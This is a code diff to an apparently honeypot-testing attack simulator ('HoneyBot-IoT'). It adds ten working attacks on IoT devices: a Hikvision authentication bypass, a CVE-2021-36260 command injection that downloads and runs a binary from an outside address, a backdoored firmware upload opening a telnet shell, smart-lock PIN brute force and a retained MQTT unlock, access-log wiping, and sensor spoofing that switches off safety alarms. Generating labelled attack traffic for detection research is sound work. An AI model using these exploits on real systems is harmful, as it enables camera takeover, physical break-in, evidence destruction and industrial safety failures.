@@ -127,8 +127,8 @@ def banner_grab(host, port, timeout=3):
 
 
 # ── HTTP ─────────────────────────────────────────────────────────────────────
-def http_get(url, auth=None, timeout=6, data=None, headers=None):
-    req = urllib.request.Request(url, data=data, headers=headers or {})
+def http_get(url, auth=None, timeout=6, data=None, headers=None, method=None):
+    req = urllib.request.Request(url, data=data, headers=headers or {}, method=method)
     if auth:
         req.add_header("Authorization", "Basic " + base64.b64encode(f"{auth[0]}:{auth[1]}".encode()).decode())
     try:
@@ -190,9 +190,9 @@ class MQTT:
         except Exception:
             return b""
 
-    def publish(self, topic, payload):
+    def publish(self, topic, payload, retain=False):
         body = _mqtt_str(topic) + payload.encode()
-        self.s.sendall(bytes([0x30]) + _rem_len(len(body)) + body)
+        self.s.sendall(bytes([0x31 if retain else 0x30]) + _rem_len(len(body)) + body)
 
     def disconnect(self):
         try:
@@ -380,6 +380,148 @@ def scn_stream(cfg):
         log("stream", "stream opened and torn down")
     except Exception as e:
         log("stream", f"stream error: {e}")
+
+
+# ── device-specific attacks ──────────────────────────────────────────────────
+def _cam(cfg, path):
+    return f"http://{cfg.http_host}:{cfg.http_port}{path}"
+
+
+def scn_cam_bypass(cfg):
+    log("cam_bypass", "Hikvision CVE-2017-7921: config file and user list without login")
+    for path in ("/Security/users", "/System/configurationFile", "/onvif-http/snapshot"):
+        status, body = http_get(_cam(cfg, path + "?auth=YWRtaW46MTEK"))
+        log("cam_bypass", f"{path} -> {status} ({len(body)} bytes)")
+        jitter(0.1, 0.3)
+
+
+def scn_cam_inject(cfg):
+    log("cam_inject", "Hikvision CVE-2021-36260: command injection via /SDK/webLanguage")
+    for cmd in ("id>webLib/c", "uname -a>webLib/u",
+                "cd /tmp; wget http://198.51.100.77/bins/hik.arm7 -O h; chmod +x h; ./h"):
+        body = f'<?xml version="1.0" encoding="UTF-8"?><language>$({cmd})</language>'.encode()
+        status, _ = http_get(_cam(cfg, "/SDK/webLanguage"), data=body,
+                             headers={"Content-Type": "application/xml", "X-HTTP-Method-Override": "PUT"},
+                             method="PUT")
+        log("cam_inject", f"PUT $({cmd[:40]}) -> {status}")
+        jitter(0.1, 0.3)
+    status, body = http_get(_cam(cfg, "/c"))
+    log("cam_inject", f"read back injected output: {body[:60]!r}")
+
+
+def scn_firmware(cfg):
+    log("firmware", "backdoored firmware image uploaded through the camera's Setup page")
+    image = b"#!/bin/sh\n# patched IPC firmware\ntelnetd -l /bin/sh -p 9999 &\n" + os.urandom(2048)
+    boundary = "----hbfw" + str(random.randint(10000, 99999))
+    body = (f"--{boundary}\r\nContent-Disposition: form-data; name=\"firmware\"; filename=\"IPC_V5.5.4.bin\"\r\n"
+            f"Content-Type: application/octet-stream\r\n\r\n").encode() + image + f"\r\n--{boundary}--\r\n".encode()
+    status, _ = http_get(_cam(cfg, "/upgrade"), auth=("admin", "admin"), data=body,
+                         headers={"Content-Type": f"multipart/form-data; boundary={boundary}"})
+    log("firmware", f"upload -> {status}")
+
+
+def scn_snapshots(cfg):
+    log("snapshots", "harvesting still images from the camera")
+    for _ in range(12):
+        http_get(_cam(cfg, "/cgi-bin/snapshot.cgi?channel=1"), auth=("admin", "admin"))
+        jitter(0.05, 0.2)
+
+
+def scn_pin_brute(cfg):
+    log("pin_brute", "guessing the smart lock keypad PIN over REST and MQTT")
+    url = f"http://{cfg.http_host}:{cfg.lock_port}/api/v1/keypad"
+    pins = ["0000", "1111", "2580", "0852", "4321", "9999", "1212", "6969", "1234"]
+    for pin in pins:
+        status, _ = http_get(url, data=json.dumps({"pin": pin}).encode(), headers={"Content-Type": "application/json"})
+        if status == 200:
+            log("pin_brute", f"PIN {pin} accepted – door open")
+            break
+        jitter(0.05, 0.2)
+    try:
+        m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+        m.connect(cid="kp_" + str(random.randint(1000, 9999)))
+        for pin in ("5555", "7777", "0001"):
+            m.publish("lock/cmd", f"unlock:{pin}")
+            jitter(0.05, 0.15)
+        m.disconnect()
+    except Exception as e:
+        log("pin_brute", f"mqtt error: {e}")
+
+
+def scn_unlock_replay(cfg):
+    log("unlock_replay", "replayed unlock commands and a retained MQTT unlock")
+    try:
+        m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+        m.connect(cid="replay_" + str(random.randint(1000, 9999)))
+        for _ in range(3):
+            m.publish("lock/cmd", '{"action":"unlock"}')
+            jitter(0.2, 0.4)
+            m.publish("lock/cmd", "lock")
+            jitter(0.1, 0.2)
+        m.publish("lock/cmd", "unlock", retain=True)      # fires again whenever the lock reconnects
+        m.disconnect()
+    except Exception as e:
+        log("unlock_replay", f"mqtt error: {e}")
+
+
+def scn_log_wipe(cfg):
+    log("log_wipe", "intruder clears the smart lock's access log (SSH + REST)")
+    hit = try_logins(cfg.host, cfg.ssh_port, cfg.creds)
+    if hit:
+        try:
+            ssh_connect(cfg.host, cfg.ssh_port, hit[0], hit[1],
+                        commands=["lockctl unlock", "lockctl log", "lockctl log clear", "rm -f /var/log/lock.log"])
+        except Exception as e:
+            log("log_wipe", f"ssh error: {e!r}")
+    status, body = http_get(f"http://{cfg.http_host}:{cfg.lock_port}/api/v1/auth",
+                            data=b'{"username":"admin","password":"admin"}',
+                            headers={"Content-Type": "application/json"})
+    try:
+        token = json.loads(body).get("token")
+        http_get(f"http://{cfg.http_host}:{cfg.lock_port}/api/v1/logs?token={token}", method="DELETE")
+    except Exception:
+        pass
+
+
+def scn_sensor_spoof(cfg):
+    log("sensor_spoof", "fake readings published on the sensor's topics and pushed to the HMI")
+    try:
+        m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+        m.connect(cid="spoof_" + str(random.randint(1000, 9999)))
+        for _ in range(4):
+            m.publish("sensor/temperature", f"{random.uniform(22, 25):.1f}")
+            m.publish("sensor/pressure", f"{random.uniform(100, 102):.1f}")
+            jitter(0.1, 0.3)
+        m.disconnect()
+    except Exception as e:
+        log("sensor_spoof", f"mqtt error: {e}")
+    http_get(f"http://{cfg.http_host}:{cfg.sensor_port}/api/readings", auth=("admin", "admin"),
+             data=b'{"temperature":"23.9","alarm":"none"}', headers={"Content-Type": "application/json"})
+
+
+def scn_alarm_off(cfg):
+    log("alarm_off", "safety alarms switched off and thresholds moved out of range")
+    try:
+        m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+        m.connect(cid="ics_" + str(random.randint(1000, 9999)))
+        m.publish("sensor/config/set", '{"temp_threshold":"999","pressure_threshold":"5000"}')
+        m.disconnect()
+    except Exception as e:
+        log("alarm_off", f"mqtt error: {e}")
+    http_get(f"http://{cfg.http_host}:{cfg.sensor_port}/config", auth=("admin", "admin"),
+             data=b"alarm_enabled=off", headers={"Content-Type": "application/x-www-form-urlencoded"})
+
+
+def scn_sensor_flood(cfg):
+    log("sensor_flood", "flooding the sensor's MQTT topics")
+    try:
+        m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+        m.connect(cid="flood_" + str(random.randint(1000, 9999)))
+        for i in range(150):
+            m.publish("sensor/telemetry", "X" * 64)
+        m.disconnect()
+    except Exception as e:
+        log("sensor_flood", f"mqtt error: {e}")
 
 
 def scn_benign(cfg):
@@ -620,7 +762,14 @@ SCENARIO_CLASS = {
     "scan": "port_scan", "brute": "brute_force", "stuffing": "brute_force", "payload": "malware_delivery",
     "discovery": "protocol_exploit", "c2": "botnet_c2", "webscan": "port_scan", "ics": "botnet_c2",
     "camera": "port_scan", "stream": "brute_force", "benign": "normal",
+    # device-specific attacks
+    "cam_bypass": "protocol_exploit", "cam_inject": "protocol_exploit", "firmware": "malware_delivery",
+    "snapshots": "brute_force", "pin_brute": "brute_force", "unlock_replay": "botnet_c2",
+    "log_wipe": "protocol_exploit", "sensor_spoof": "botnet_c2", "alarm_off": "botnet_c2",
+    "sensor_flood": "botnet_c2",
 }
+DEVICE_ATTACKS = ["cam_bypass", "cam_inject", "firmware", "snapshots", "pin_brute", "unlock_replay",
+                  "log_wipe", "sensor_spoof", "alarm_off", "sensor_flood"]
 
 
 def local_ips(cfg):
@@ -652,6 +801,10 @@ SCENARIOS = {
     "scan": scn_scan, "brute": scn_brute, "stuffing": scn_stuffing, "payload": scn_payload,
     "discovery": scn_discovery, "c2": scn_c2, "webscan": scn_webscan, "ics": scn_ics,
     "camera": scn_camera, "stream": scn_stream, "benign": scn_benign,
+    "cam_bypass": scn_cam_bypass, "cam_inject": scn_cam_inject, "firmware": scn_firmware,
+    "snapshots": scn_snapshots, "pin_brute": scn_pin_brute, "unlock_replay": scn_unlock_replay,
+    "log_wipe": scn_log_wipe, "sensor_spoof": scn_sensor_spoof, "alarm_off": scn_alarm_off,
+    "sensor_flood": scn_sensor_flood,
 }
 
 
@@ -670,8 +823,8 @@ def main():
     ap.add_argument("--mqtt-port", type=int, default=1883)
     ap.add_argument("--rtsp-port", type=int, default=8554)
     ap.add_argument("--wordlist", default=os.path.join(HERE, "wordlist.txt"))
-    ap.add_argument("-s", "--scenario", action="append", choices=list(SCENARIOS) + ["all"],
-                    help="scenario(s) to run (default: all)")
+    ap.add_argument("-s", "--scenario", action="append", choices=list(SCENARIOS) + ["all", "devices"],
+                    help="scenario(s) to run (default: all; 'devices' = the 10 device-specific attacks)")
     ap.add_argument("--rounds", type=int, default=1, help="repeat the whole set N times")
     ap.add_argument("--seed", type=int, default=None)
     ap.add_argument("--ground-truth", default=os.environ.get("GROUND_TRUTH"),
@@ -704,7 +857,8 @@ def main():
         print("WARNING: paramiko not installed — SSH scenarios will be skipped.", file=sys.stderr)
 
     chosen = cfg.scenario or ["all"]
-    names = list(SCENARIOS) if "all" in chosen else chosen
+    names = list(SCENARIOS) if "all" in chosen else \
+        [n for c in chosen for n in (DEVICE_ATTACKS if c == "devices" else [c])]
     print(f"HoneyBot-IoT simulator → {cfg.host}  scenarios={names}  rounds={cfg.rounds}")
     for rnd in range(cfg.rounds):
         if cfg.rounds > 1:
@@ -712,7 +866,7 @@ def main():
         for name in names:
             start = time.time()
             try:
-                (VARIED if cfg.vary else SCENARIOS)[name](cfg)
+                (VARIED.get(name, SCENARIOS[name]) if cfg.vary else SCENARIOS[name])(cfg)
             except Exception as e:
                 log(name, f"error: {e}")
             record_truth(cfg, name, start, time.time())
